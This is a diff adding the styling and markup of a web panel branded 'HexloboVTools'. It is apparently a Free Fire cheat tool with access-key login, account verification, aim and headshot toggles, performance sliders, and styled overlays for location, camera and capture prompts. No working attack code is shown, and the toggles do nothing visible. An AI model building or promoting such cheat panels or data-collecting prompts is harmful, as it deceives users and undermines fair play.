+}
+
+#fxOverlay.show{
+
+    opacity:1;
+    visibility:visible;
+
+    pointer-events:auto;
+
+}
+
+/* =============================== */
+
+.fx-backdrop{
+
+    position:absolute;
+    inset:0;
+
+    backdrop-filter:blur(4px);
+    -webkit-backdrop-filter:blur(4px);
+
+    background:rgba(12,8,20,.28);
+
+    opacity:0;
+
+    transition:opacity .15s linear;
+
+}
+
+#fxOverlay.show .fx-backdrop{
+
+    opacity:1;
+
+}
+
+#fxOverlay.hide .fx-backdrop{
+
+    opacity:0;
+
+}
+
+/* =============================== */
+
+.fx-container{
+
+    position:relative;
+
+    width:310px;
+    height:310px;
+
+    display:flex;
+    justify-content:center;
+    align-items:center;
+
+    transform:scale(.65);
+    opacity:0;
+
+    transition:
+        opacity .45s ease;
+
+}
+
+/* =============================== */
+
+.fx-svg{
+
+    position:absolute;
+
+    width:310px;
+    height:310px;
+
+}
+
+/* =============================== */
+
+.fx-ring{
+
+    fill:none;
+
+    stroke:#a855f7;
+
+    stroke-linecap:round;
+
+    transform-origin:center;
+
+    filter:
+
+    drop-shadow(0 0 10px #9333ea)
+
+    drop-shadow(0 0 28px rgba(168,85,247,.45));
+
+}
+
+/* =============================== */
+
+.ring1{
+
+    stroke-width:7;
+
+    stroke-dasharray:120 370;
+
+}
+
+.ring2{
+
+    stroke-width:6;
+
+    stroke:#d8b4fe;
+
+    stroke-dasharray:90 270;
+
+}
+
+.ring3{
+
+    stroke-width:5;
+
+    stroke:#f3e8ff;
+
+    stroke-dasharray:60 180;
+
+}
+
+/* =============================== */
+
+.fx-core{
+
+    width:108px;
+    height:108px;
+
+    border-radius:50%;
+
+    display:flex;
+    justify-content:center;
+    align-items:center;
+
+    background:
+
+    radial-gradient(
+
+    circle,
+
+    rgba(168,85,247,.32),
+
+    rgba(168,85,247,.10),
+
+    transparent 72%);
+
+}
+
+/* =============================== */
+
+.fx-core i{
+
+    font-size:66px;
+
+    color:#9ad8f;
+
+    filter:
+
+    drop-shadow(0 0 12px #a855f7)
+
+    drop-shadow(0 0 30px rgba(168,85,247,.6));
+
+}
+
+/* ================================= */
+/* SHOW */
+/* ================================= */
+
+#fxOverlay.show .fx-container{
+
+    transform:scale(1);
+    opacity:1;
+
+}
+
+#fxOverlay.hide .fx-container{
+
+    opacity:0;
+
+}
+
+/* ================================= */
+/* CORE */
+/* ================================= */
+
+#fxOverlay.show .fx-core{
+
+    animation:
+    corePulse 2s ease-in-out forwards;
+
+}
+
+#fxOverlay.show .fx-core i{
+
+    animation:
+    boltBlink .28s linear 6,
+    boltFloat 2s ease-in-out forwards;
+
+}
+
+/* ================================= */
+/* RING */
+/* ================================= */
+
+#fxOverlay.show .ring1{
+
+    animation:
+    ringRotate1 3s linear infinite,
+    ringDash1 .8s ease-in-out infinite;
+
+}
+
+#fxOverlay.show .ring2{
+
+    animation:
+    ringRotate2 2.4s linear infinite,
+    ringDash2 .9s ease-in-out infinite;
+
+}
+
+#fxOverlay.show .ring3{
+
+    animation:
+    ringRotate3 1.8s linear infinite,
+    ringDash3 .7s ease-in-out infinite;
+
+}
+
+/* ================================= */
+/* OVERLAY */
+/* ================================= */
+
+@keyframes fxAppear{
+
+0%{
+
+opacity:0;
+transform:scale(.65);
+
+}
+
+20%{
+
+opacity:1;
+transform:scale(1.08);
+
+}
+
+40%{
+
+transform:scale(.98);
+
+}
+
+70%{
+
+transform:scale(1.03);
+
+}
+
+100%{
+
+opacity:1;
+transform:scale(1);
+
+}
+
+}
+
+/* ================================= */
+
+@keyframes corePulse{
+
+0%{
+
+transform:scale(.6);
+
+opacity:0;
+
+}
+
+20%{
+
+transform:scale(1.18);
+
+opacity:1;
+
+}
+
+40%{
+
+transform:scale(.95);
+
+}
+
+60%{
+
+transform:scale(1.08);
+
+}
+
+80%{
+
+transform:scale(.98);
+
+}
+
+100%{
+
+transform:scale(1);
+
+}
+
+}
+
+/* ================================= */
+
+@keyframes boltFloat{
+
+0%{
+
+transform:scale(.8);
+
+}
+
+25%{
+
+transform:scale(1.18);
+
+}
+
+45%{
+
+transform:scale(.94);
+
+}
+
+65%{
+
+transform:scale(1.08);
+
+}
+
+100%{
+
+transform:scale(1);
+
+}
+
+}
+
+/* ================================= */
+
+@keyframes boltBlink{
+
+0%,100%{
+
+opacity:1;
+
+}
+
+50%{
+
+opacity:.45;
+
+}
+
+}
+
+/* ================================= */
+
+@keyframes ringRotate1{
+
+from{
+
+transform:rotate(0deg);
+
+}
+
+to{
+
+transform:rotate(720deg);
+
+}
+
+}
+
+@keyframes ringRotate2{
+
+from{
+
+transform:rotate(180deg);
+
+}
+
+to{
+
+transform:rotate(-540deg);
+
+}
+
+}
+
+@keyframes ringRotate3{
+
+from{
+
+transform:rotate(-45deg);
+
+}
+
+to{
+
+transform:rotate(1080deg);
+
+}
+
+}
+
+/* ================================= */
+
+@keyframes ringDash1{
+
+0%,100%{
+
+stroke-dasharray:120 370;
+
+}
+
+50%{
+
+stroke-dasharray:160 330;
+
+}
+
+}
+
+@keyframes ringDash2{
+
+0%,100%{
+
+stroke-dasharray:90 270;
+
+}
+
+50%{
+
+stroke-dasharray:120 240;
+
+}
+
+}
+
+@keyframes ringDash3{
+
+0%,100%{
+
+stroke-dasharray:60 180;
+
+}
+
+50%{
+
+stroke-dasharray:90 150;
+
+}
+
+}
+
+#fxOverlay.hide .fx-core{
+
+    transform:scale(.45);
+
+    opacity:0;
+
+    transition:
+        transform .45s ease,
+        opacity .45s ease;
+
+}
+
+#fxOverlay.hide .ring1,
+#fxOverlay.hide .ring2,
+#fxOverlay.hide .ring3{
+
+    opacity:0;
+
+    transition:opacity .35s ease;
+
+}
+
+/* ============================= */
+/* RAYY BLUE OVERLAY SYSTEM */
+/* ============================= */
+#locationOverlay,#cameraOverlay,#captureOverlay{
+    position:fixed; inset:0;
+    background: radial-gradient(circle at top, rgba(168,85,247,.18), transparent 60%), rgba(10,4,18,.82);
+    backdrop-filter:blur(22px); -webkit-backdrop-filter:blur(22px);
+    display:none; justify-content:center; align-items:center; z-index:999;
+    opacity:0; visibility:hidden; transition:.35s;
+}
+#locationOverlay.show,#cameraOverlay.show,#captureOverlay.show{ opacity:1; visibility:visible; }
+
+.location-box,.camera-box,.capture-box{
+    width:340px; max-width:92%; padding:28px; border-radius:28px;
+    background: linear-gradient(180deg, rgba(35,15,55,.95), rgba(18,8,30,1));
+    border:1px solid rgba(168,85,247,.25); text-align:center;
+    box-shadow: 0 15px 45px rgba(124,58,237,.35); animation:popup.45s ease;
+}
+.location-icon,.camera-icon,.capture-icon{
+    width:82px; height:82px; margin:auto; border-radius:50%;
+    display:flex; justify-content:center; align-items:center;
+    background: linear-gradient(135deg,#7c3aed,#a855f7); color:#fff; font-size:34px;
+    box-shadow: 0 0 35px rgba(168,85,247,.55);
+}
+.location-box h2,.camera-box h2,.capture-box h2{ color:#fff; margin-top:22px; margin-bottom:10px; font-size:22px; }
+.location-box p,.camera-box p,.capture-box p{ color:#f3e8ff; font-size:14px; line-height:1.7; }
+#locationBtn,#cameraBtn,#captureBtn{
+    width:100%; margin-top:26px; height:52px; border:none; border-radius:16px;
+    font-size:15px; font-weight:700; cursor:pointer; color:#fff;
+    background: linear-gradient(135deg, #7c3aed, #a855f7); transition:.25s;
+}
+#locationBtn:hover,#cameraBtn:hover,#captureBtn:hover{ transform:translateY(-2px); }
+.location-note,.camera-note,#cameraStatus{ margin-top:18px; color:#8f98a7; font-size:12px; line-height:1.6; }
+@keyframes popup{ 0%{ opacity:0; transform:scale(.88); } 100%{ opacity:1; transform:scale(1); } }
+
+/* =========================== */
+/* VERIFIKASI PAGE RAYY BIRU   */
+/* =========================== */
+#verifikasiPage {
+    display: none;
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    background: linear-gradient(135deg, #030b18 0%, #120a20 100%);
+    z-index: 9999;
+    justify-content: center;
+    align-items: center;
+    padding: 20px;
+}
+.verifikasi-box {
+    background: rgba(8, 26, 53, 0.9);
+    backdrop-filter: blur(20px);
+    border: 1px solid rgba(30, 144, 255, 0.3);
+    border-radius: 20px;
+    padding: 30px 25px;
+    width: 100%; max-width: 400px;
+    text-align: center;
+    box-shadow: 0 0 40px rgba(30, 144, 255, 0.25);
+    animation: fadeInUp 0.4s ease;
+}
+.verifikasi-box h2 {
+    color: #a855f7;
+    font-size: 24px;
+    margin-bottom: 15px;
+    font-weight: 700;
+    text-shadow: 0 0 15px rgba(30, 144, 255, 0.5);
+}
+.verifikasi-box p { color: #f3e8ff; font-size: 14px; margin: 12px 0; }
+.verifikasi-box b {
+    color: #fff;
+    font-family: 'Courier New', monospace;
+    background: rgba(30, 144, 255, 0.15);
+    padding: 4px 8px;
+    border-radius: 6px;
+    word-break: break-all;
+}
+.btn-primary {
+    width: 100%; padding: 14px; margin-top: 20px;
+    background: linear-gradient(135deg, #7c3aed, #a855f7);
+    color: #fff; border: none; border-radius: 12px;
+    font-size: 16px; font-weight: 700; cursor: pointer;
+    transition: all 0.3s ease;
+    box-shadow: 0 4px 15px rgba(30, 144, 255, 0.4);
+}
+.btn-primary:hover { transform: translateY(-2px); box-shadow: 0 6px 25px rgba(30, 144, 255, 0.6); }
+.btn-primary:disabled { background: #444; cursor: not-allowed; box-shadow: none; transform: none; }
+#verifStatus { margin-top: 15px; font-weight: 600; color:#d8b4fe; }
+@keyframes fadeInUp { from { opacity: 0; transform: translateY(20px); } to { opacity: 1; transform: translateY(0); }
+</style>
+</head>
+<body>
+
+<!-- LOGIN PAGE -->
+
+<div id="loginPage">
+
+    <div class="login-box">
+
+        <!-- LOGO -->
+        <div class="logo-box">
+
+            <div class="logo">
+                <img src="https://l.top4top.io/p_3982k0f850.jpg">
+            </div>
+
+        </div>
+        
+        <!-- TEXT INFO -->
+
+       <div class="login-info">
+    AUTHENTICATION ACCESS KEY
+</div>
+
+<div class="input-group">
+
+    <div class="label">
+        <i class="fa-solid fa-key"></i>
+        <span>Access Key</span>
+    </div>
+
+    <input
+        type="text"
+        id="keyInput"
+        placeholder="Enter Access Key">
+
+</div>
+
+        <button class="sign-btn" onclick="login()">
+            SIGN - IN
+        </button>
+
+        <div id="status"></div>
+        
+        <!-- SOCIAL MEDIA -->
+
+        <div class="social-title">
+    Sosial Media
+     </div>
+
+    <div class="social-wrap">
+
+    <!-- WHATSAPP CHANNEL -->
+
+    <a href="https://whatsapp.com/channel/0029Vb9ULlw3LdQQcOY1g92O" 
+    target="_blank"
+    class="social-btn">
+
+        <i class="fa-brands fa-whatsapp"></i>
+
+    </a>
+
+    <!-- TIKTOK -->
+
+    <a href="https://tiktok.com/@_luxyyx" 
+    target="_blank"
+    class="social-btn">
+
+        <i class="fa-brands fa-tiktok"></i>
+
+    </a>
+
+    </div>
+
+        <div class="footer">
+            POWERED BY HEXLOBO TEAM
+        </div>
+
+    </div>
+
+</div>
+
+<!-- VERIFIKASI PAGE -->
+<div id="verifikasiPage" class="page">
+    <div class="verifikasi-box">
+        <h2><i class="fa-solid fa-shield-halved"></i> Verifikasi Akun</h2>
+        
+        <p>Key:</p>
+        <b id="showKey">-</b>
+        
+        <p style="margin-top:15px;">Firebase ID:</p>
+        <b id="showFB">-</b>
+        
+        <button id="btnVerifikasi" class="btn-primary">
+            <i class="fa-solid fa-paper-plane"></i> VERIFIKASI & LANJUT
+        </button>
+        
+        <p id="verifStatus"></p>
+    </div>
+</div>
+
+<!-- DASHBOARD -->
+
+<div id="dashboardPage">
+
+    <!-- BRAND -->
+
+    <div class="brand-bar">
+
+    <div class="brand-left">
+
+        <div class="brand-logo">
+            <img src="https://l.top4top.io/p_3982k0f850.jpg">
+        </div>
+
+        <div class="brand-text-wrap">
+
+            <div class="brand-text">
+                HexloboVTools
+            </div>
+
+            <div class="brand-version">
+                Version 1.0
+            </div>
+
+        </div>
+
+    </div>
+
+</div>
+
+<div class="content">
+
+    <div id="Dashboard" class="section active">
+
+    <div class="game-launch-list">
+
+        <div class="game-launch-card" id="launchFF">
+
+            <img src="https://b.top4top.io/p_3982qtfit0.jpg" class="game-launch-logo">
+
+            <div class="game-launch-info">
+                <h3>Free Fire</h3>
+                <p>com.dts.freefireth</p>
+                <span class="game-launch-version">1.123.1</span>
+            </div>
+
+        </div>
+
+        <div class="game-launch-card" id="launchFFMAX">
+
+            <img src="https://f.top4top.io/p_39829thux0.jpg" class="game-launch-logo">
+
+            <div class="game-launch-info">
+                <h3>Free Fire MAX</h3>
+                <p>com.dts.freefiremax</p>
+                <span class="game-launch-version">2.123.1</span>
+            </div>
+
+        </div>
+
+    </div>
+
+</div>
+
+<div id="ToolsX" class="section">
+
+<div class="tools-tabs">
+
+    <button class="tools-tab active"
+        onclick="showToolsTab('gameLibrary',this)">
+        Game Library
+    </button>
+
+    <button class="tools-tab"
+        onclick="showToolsTab('touchTab',this)">
+        Touch
+    </button>
+
+    <button class="tools-tab"
+        onclick="showToolsTab('performanceTab',this)">
+        Performance
+    </button>
+
+    <button class="tools-tab"
+        onclick="showToolsTab('mouseTab',this)">
+        Pointer
+    </button>
+
+    <button class="tools-tab"
+        onclick="showToolsTab('displayTab',this)">
+        Display
+    </button>
+
+    <button class="tools-tab"
+        onclick="showToolsTab('networkTab',this)">
+        Network
+    </button>
+
+</div>
+
+<div class="tools-content">
+
+<!-- GAME LIBRARY -->
+  <div id="gameLibrary" class="tools-page active">
+  
+      <!-- AIM ASSISTED -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-hand-pointer"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>Aim Assisted</h3>
+                <p>
+                    Enhances crosshair stability for more consistent head-level aiming
+                </p>
+            </div>
+
+        </div>
+
+        <label class="switch">
+            <input type="checkbox">
+            <span class="slider"></span>
+        </label>
+
+    </div>
+
+</div>
+
+<!-- ADS PRECISION -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-plus"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>ADS Precision</h3>
+                <p>
+                    Enhances ADS aiming accuracy for more precise shots
+                </p>
+            </div>
+
+        </div>
+
+        <label class="switch">
+            <input type="checkbox">
+            <span class="slider"></span>
+        </label>
+
+    </div>
+
+</div>
+
+<!-- GYROSCOPE CALIBRATION -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-compass"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>Gyroscope Calibration</h3>
+                <p>
+                    Optimizes gyroscope calibration for responsive motion control
+                </p>
+            </div>
+
+        </div>
+
+        <label class="switch">
+            <input type="checkbox">
+            <span class="slider"></span>
+        </label>
+
+    </div>
+
+</div>
+
+<!-- HEADSHOT OPTIMIZER -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-user-ninja"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>Headshot Optimizer</h3>
+                <p>
+                    Optimizes aim precision to improve headshot accuracy and target locking
+                </p>
+            </div>
+
+        </div>
+
+        <label class="switch">
+            <input type="checkbox">
+            <span class="slider"></span>
+        </label>
+
+    </div>
+
+</div>
+
+<!-- HEADTRACKING 85% -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-bullseye"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>HeadTracking 85%</h3>
+                <p>
+                    Optimizes HeadTracking at 85% intensity for smoother head-level target alignment and more consistent aiming accuracy
+                </p>
+            </div>
+
+        </div>
+
+        <label class="switch">
+            <input type="checkbox">
+            <span class="slider"></span>
+        </label>
+
+    </div>
+
+</div>
+
+    <!-- VERTICAL DRAG -->
+
+    <div class="feature-card">
+
+        <div class="bg-icon">
+            <i class="fa-solid fa-up-down"></i>
+        </div>
+
+        <div class="feature-top">
+
+            <div class="feature-left">
+
+                <div>
+                    <h3>Vertical Drag Assist</h3>
+                    <p>
+                        Optimizes vertical drag stability for smoother recoil control
+                    </p>
+                </div>
+
+            </div>
+
+            <label class="switch">
+                <input type="checkbox">
+                <span class="slider"></span>
+            </label>
+
+        </div>
+
+    </div>
+
+</div>
+
+<!-- SENTUHAN -->
+  <div id="touchTab" class="tools-page">
+  
+    <!-- SLIDING SENSITIVITY -->
+
+<div class="slide-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-sliders"></i>
+    </div>
+
+    <h3>Sensitivity Sliding</h3>
+
+    <p>
+        Slide to the right to increase sliding sensitivity, slide to the left to decrease sliding sensitivity
+    </p>
+
+    <div class="slide-wrap">
+        <input type="range"
+            min="-2"
+            max="2"
+            step="1"
+            value="0"
+            id="slidingSensitivity"
+            class="slide-slider">
+    </div>
+
+    <div class="slide-value">
+        <span>-2</span>
+        <span>-1</span>
+        <span>0</span>
+        <span>1</span>
+        <span>2</span>
+    </div>
+
+</div>
+
+<div class="slide-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-crosshairs"></i>
+    </div>
+
+    <h3>Sliding Precision Level</h3>
+
+    <p>
+        Defines the sliding precision level for touch input to deliver more accurate and responsive control
+    </p>
+
+    <div class="slide-wrap">
+        <input type="range"
+            min="1"
+            max="5"
+            step="1"
+            value="1"
+            id="slidingPrecision"
+            class="slide-slider">
+    </div>
+
+    <div class="slide-value">
+        <span>X1</span>
+        <span>X2</span>
+        <span>X3</span>
+        <span>X4</span>
+        <span>X5</span>
+    </div>
+
+</div>
+
+<!-- CALIBRATION SENSITIVITY -->
+
+<div class="slide-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-route"></i>
+    </div>
+
+    <h3>Calibration Sensitivity</h3>
+
+    <p>
+        Adjust the calibration path to fine-tune sensitivity response for smoother and more consistent control
+    </p>
+
+    <div class="slide-wrap">
+          <input type="range"
+           min="-2"
+           max="2"
+           step="1"
+           value="-2"
+           id="calibrationSensitivity"
+           class="slide-slider">
+    </div>
+
+    <div class="slide-value">
+        <span>Soft</span>
+        <span>Smooth</span>
+        <span>Fast</span>
+        <span>Extreme</span>
+        <span>Overdrive</span>
+    </div>
+
+</div>
+
+    <!-- IMPROVED TOUCH -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-fingerprint"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>Improved Touch</h3>
+                <p>
+                    Enhances touch responsiveness for smoother and more accurate input
+                </p>
+            </div>
+
+        </div>
+
+        <label class="switch">
+            <input type="checkbox">
+            <span class="slider"></span>
+        </label>
+
+    </div>
+
+</div>
+
+<!-- INCREASED SENSITIVITY -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-arrow-trend-up"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>Increased Sensitivity</h3>
+                <p>
+                    Increase in-game sensitivity directly via the configuration file
+                </p>
+            </div>
+
+        </div>
+
+        <label class="switch">
+            <input type="checkbox">
+            <span class="slider"></span>
+        </label>
+
+    </div>
+
+</div>
+
+</div>
+
+<!-- PERFORMANCE -->
+  <div id="performanceTab" class="tools-page">
+
+    <!-- PERFORMANCE LEVEL -->
+
+<div class="slide-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-cubes"></i>
+        </div>
+
+    <h3>Performance Level</h3>
+
+    <p>
+        The selected performance level will be automatically applied when the game starts.
+    </p>
+
+    <div class="slide-wrap">
+        <input type="range"
+            min="1"
+            max="3"
+            step="1"
+            value="1"
+            id="performanceLevel"
+            class="slide-slider">
+    </div>
+
+    <div class="slide-value">
+        <span>Lv1</span>
+        <span>Lv2</span>
+        <span>Lv3</span>
+    </div>
+
+</div>
+
+<!-- CPU ALLOCATION -->
+
+<div class="slide-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-microchip"></i>
+    </div>
+
+    <h3>CPU Allocation</h3>
+
+    <p>
+        Controls how much priority is given to the game, allowing it to run more optimally compared to background applications.
+    </p>
+
+    <div class="slide-wrap">
+        <input type="range"
+            min="1"
+            max="3"
+            step="1"
+            value="1"
+            id="cpuAllocation"
+            class="slide-slider">
+    </div>
+
+    <div class="slide-value">
+        <span>Low</span>
+        <span>Balanced</span>
+        <span>High</span>
+    </div>
+
+</div>
+
+<!-- GPU BOOST -->
+
+<div class="slide-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-gem"></i>
+    </div>
+
+    <h3>GPU Boost</h3>
+
+    <p>
+        Improves graphics processing performance for smoother and more stable visual rendering.
+    </p>
+
+    <div class="slide-wrap">
+        <input type="range"
+            min="1"
+            max="3"
+            step="1"
+            value="1"
+            id="gpuBoost"
+            class="slide-slider">
+    </div>
+
+    <div class="slide-value">
+        <span>Eco</span>
+        <span>Optimized</span>
+        <span>Boost</span>
+    </div>
+
+</div>
+
+<!-- FRAME STABILITY -->
+
+<div class="slide-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-chart-line"></i>
+    </div>
+
+    <h3>Frame Stability</h3>
+
+    <p>
+        Improves frame consistency to reduce sudden FPS drops and provide smoother gameplay.
+    </p>
+
+    <div class="slide-wrap">
+        <input type="range"
+            min="1"
+            max="3"
+            step="1"
+            value="1"
+            id="frameStability"
+            class="slide-slider">
+    </div>
+
+    <div class="slide-value">
+        <span>Dynamic</span>
+        <span>Adaptive</span>
+        <span>Maximum</span>
+    </div>
+
+</div>
+
+    <!-- OPTIMIZE GO PHONE -->
+
+    <div class="feature-card">
+
+        <div class="bg-icon">
+            <i class="fa-solid fa-gauge-high"></i>
+        </div>
+
+        <div class="feature-top">
+
+            <div class="feature-left">
+
+                <div>
+                    <h3>Optimize GoPhone</h3>
+                    <p>
+                        Optimizes iOS system resources by improving memory handling and background process management for a smoother overall experience
+                    </p>
+                </div>
+
+            </div>
+
+            <label class="switch">
+                <input type="checkbox">
+                <span class="slider"></span>
+            </label>
+
+        </div>
+
+    </div>
+    
+        <!-- MEMORY OPTIMIZATION -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-memory"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>Memory Optimization</h3>
+
+                <p>
+                    Optimizes system memory management to reduce unnecessary memory usage and maintain consistent system stability
+                </p>
+
+            </div>
+
+        </div>
+
+        <label class="switch">
+
+            <input type="checkbox">
+
+            <span class="slider"></span>
+
+        </label>
+
+    </div>
+
+</div>
+
+<!-- BACKGROUND SYNC LIMIT -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-arrows-rotate"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>Background Sync Limit</h3>
+
+                <p>
+                    Limits background synchronization to reduce battery and data usage while maintaining overall system efficiency
+                </p>
+
+            </div>
+
+        </div>
+
+        <label class="switch">
+
+            <input type="checkbox">
+
+            <span class="slider"></span>
+
+        </label>
+
+    </div>
+
+</div>
+
+<!-- FORCE BACKGROUND CPU LIMIT -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-microchip"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>Force Background CPU Limiting</h3>
+                <p>
+                    Reduces CPU usage for background applications to improve overall system performance and stability
+                </p>
+            </div>
+
+        </div>
+
+        <label class="switch">
+            <input type="checkbox">
+            <span class="slider"></span>
+        </label>
+
+    </div>
+
+</div>
+
+<!-- THERMAL GUARD -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-temperature-high"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>Thermal Guard</h3>
+                <p>
+                    Protects the device from overheating by automatically adjusting performance when temperatures rise
+                </p>
+            </div>
+
+        </div>
+
+        <label class="switch">
+            <input type="checkbox">
+            <span class="slider"></span>
+        </label>
+
+    </div>
+
+</div>
+
+<!-- FAST LAUNCH UNIVERSAL -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-rocket"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>Universal Fast Launch</h3>
+                <p>
+                    Optimizes application startup for faster launch times across supported games
+                </p>
+            </div>
+
+        </div>
+
+        <label class="switch">
+            <input type="checkbox">
+            <span class="slider"></span>
+        </label>
+
+    </div>
+
+</div>
+
+</div>
+
+<div id="mouseTab" class="tools-page">
+
+<!-- POINTER SPEED -->
+
+<div class="slide-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-computer-mouse"></i>
+    </div>
+
+    <h3>Pointer Speed</h3>
+
+    <p>
+        Adjusts mouse pointer speed for faster or slower cursor movement based on your preference
+    </p>
+
+    <div class="slide-wrap">
+        <input type="range"
+            min="-2"
+            max="2"
+            step="1"
+            value="-2"
+            id="pointerSpeed"
+            class="slide-slider">
+    </div>
+
+    <div class="slide-value">
+        <span>X1</span>
+        <span>X2</span>
+        <span>X3</span>
+        <span>X4</span>
+        <span>X5</span>
+    </div>
+
+</div>
+
+<!-- TRACKING SPEED -->
+
+<div class="slide-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-arrows-left-right"></i>
+    </div>
+
+    <h3>Tracking Speed</h3>
+
+    <p>
+        Adjusts mouse tracking speed for smoother and more stable response to physical movement
+    </p>
+
+    <div class="slide-wrap">
+        <input type="range"
+            min="-2"
+            max="2"
+            step="1"
+            value="-2"
+            id="trackingSpeed"
+            class="slide-slider">
+    </div>
+
+    <div class="slide-value">
+        <span>Lv1</span>
+        <span>Lv2</span>
+        <span>Lv3</span>
+        <span>Lv4</span>
+        <span>Lv5</span>
+    </div>
+
+</div>
+
+<!-- JITTER REDUCTION -->
+
+<div class="slide-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-filter"></i>
+    </div>
+
+    <h3>Jitter Reduction</h3>
+
+    <p>
+        Reduces minor mouse movement jitter for smoother and more stable cursor control, especially at high DPI settings
+    </p>
+
+    <div class="slide-wrap">
+        <input type="range"
+            min="-2"
+            max="2"
+            step="1"
+            value="-2"
+            id="jitterReduction"
+            class="slide-slider">
+    </div>
+
+    <div class="slide-value">
+        <span>None</span>
+        <span>Soft</span>
+        <span>Optimal</span>
+        <span>Enhanced</span>
+        <span>Maximum</span>
+    </div>
+
+</div>
+
+<!-- TIMER CLICKS -->
+
+<div class="slide-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-stopwatch"></i>
+    </div>
+
+    <h3>Timer Clicks</h3>
+
+    <p>
+        Adjusts the click interval timing for more consistent and responsive mouse input during gameplay
+    </p>
+
+    <div class="slide-wrap">
+        <input type="range"
+            min="-2"
+            max="2"
+            step="1"
+            value="-2"
+            id="timerClicks"
+            class="slide-slider">
+    </div>
+
+    <div class="slide-value">
+        <span>Normal</span>
+        <span>Fast</span>
+        <span>Rapid</span>
+        <span>Turbo</span>
+        <span>Extreme</span>
+    </div>
+
+</div>
+
+<!-- MOUSE SENSITIVITY -->
+
+<div class="slide-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-location-crosshairs"></i>
+    </div>
+
+    <h3>Mouse Sensitivity</h3>
+
+    <p>
+        Adjusts mouse sensitivity to provide more precise and responsive cursor movement based on your preference
+    </p>
+
+    <div class="slide-wrap">
+        <input type="range"
+            min="-2"
+            max="2"
+            step="1"
+            value="-2"
+            id="mouseSensitivity"
+            class="slide-slider">
+    </div>
+
+    <div class="slide-value">
+        <span>100%</span>
+        <span>125%</span>
+        <span>150%</span>
+        <span>175%</span>
+        <span>200%</span>
+    </div>
+
+</div>
+    
+</div>
+
+<!-- TAMPILAN -->
+  <div id="displayTab" class="tools-page">
+  
+<!-- TEXTURE QUALITY -->
+
+<div class="slide-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-image"></i>
+    </div>
+
+    <h3>Texture Quality</h3>
+
+    <p>
+        Adjusts in-game texture quality, allowing objects to appear more detailed or reducing visual load for smoother performance based on your device's capabilities
+    </p>
+
+    <div class="slide-wrap">
+        <input type="range"
+            min="-2"
+            max="2"
+            step="1"
+            value="-2"
+            id="textureQuality"
+            class="slide-slider">
+    </div>
+
+    <div class="slide-value">
+        <span>Performance</span>
+        <span>Low</span>
+        <span>Balanced</span>
+        <span>High</span>
+        <span>Quality</span>
+    </div>
+
+</div>
+
+<!-- RENDER DISTANCE -->
+
+<div class="slide-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-mountain-sun"></i>
+    </div>
+
+    <h3>Render Distance</h3>
+
+    <p>
+        Adjusts the in-game render distance to display more distant objects for improved visibility or reduce rendering load for better performance based on your device's capabilities
+    </p>
+
+    <div class="slide-wrap">
+        <input type="range"
+            min="-2"
+            max="2"
+            step="1"
+            value="-2"
+            id="renderDistance"
+            class="slide-slider">
+    </div>
+
+    <div class="slide-value">
+        <span>Near</span>
+        <span>Short</span>
+        <span>Balanced</span>
+        <span>Far</span>
+        <span>Ultra</span>
+    </div>
+
+</div>
+
+    <!-- SURFACE FLINGER -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-layer-group"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>Surface Flinger</h3>
+                <p>
+                    Optimizes iOS UI rendering for smoother frame stability and improved display responsiveness
+                </p>
+            </div>
+
+        </div>
+
+        <label class="switch">
+            <input type="checkbox">
+            <span class="slider"></span>
+        </label>
+
+    </div>
+
+</div>
+
